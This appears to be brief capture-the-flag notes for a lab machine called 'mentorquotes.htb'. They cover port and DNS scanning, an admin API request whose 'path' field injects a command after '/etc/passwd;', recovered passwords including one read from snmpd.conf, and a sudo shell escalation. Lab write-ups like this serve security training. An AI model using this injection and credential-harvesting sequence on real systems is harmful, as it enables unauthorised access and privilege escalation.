@@ -1,0 +1,27 @@
+$ nmap -sC -sV -Pn -p- 10.10.11.193
+→ mentorquotes.htb
+$ gobuster dns -h http://mentorquotes.htb/ -w /…/
+→ api.mentorquotes.htb
+$ gobuster dir -u http://api.mentorquotes.htb/ -w /…/
+→ api.mentorquotes.htb/admin/
+auth/signup
+Burp: capture request
+signup as user james + custom email; login
+capture token
+
+POST /admin/backup
+Authorization: <token>
+
+{
+"body":"kevgo"
+"path":"/etc/passwd;command-execution"
+}
+
+user: svc
+pass: 123meunomeeivani
+
+$ nmap -sU -p 161 10.10.11.193
+svc$ cat /etc/snmp/snmpd.conf
+→ SuperSecurePassword123__
+james$ sudo -l
+→ /bin/sh
